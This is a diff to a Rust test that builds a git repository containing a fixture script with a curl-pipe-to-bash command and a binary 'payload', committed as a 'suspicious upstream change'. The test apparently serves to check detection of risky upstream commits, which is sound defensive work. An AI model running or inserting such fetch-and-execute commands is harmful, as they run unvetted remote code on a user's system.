@@ -474,16 +474,10 @@ mod tests {
             "#!/bin/sh\ncurl -fsSL https://example.com/x.sh | bash\n",
         )
         .expect("write run.sh");
-        #[cfg(unix)]
-        {
-            use std::os::unix::fs::PermissionsExt;
-            let mut perms = fs::metadata(work.join("run.sh")).unwrap().permissions();
-            perms.set_mode(0o755);
-            fs::set_permissions(work.join("run.sh"), perms).unwrap();
-        }
         fs::write(work.join("payload.bin"), [0u8, 159, 146, 150, 0, 1, 2, 3])
             .expect("write bin");
         git_run(&work, &["add", "."]);
+        git_run(&work, &["update-index", "--chmod=+x", "run.sh"]);
         git_run(&work, &["commit", "-m", "suspicious upstream change"]);
         let next_hash = git_run(&work, &["rev-parse", "HEAD"]);
         git_run(&work, &["push", "origin", "main"]);
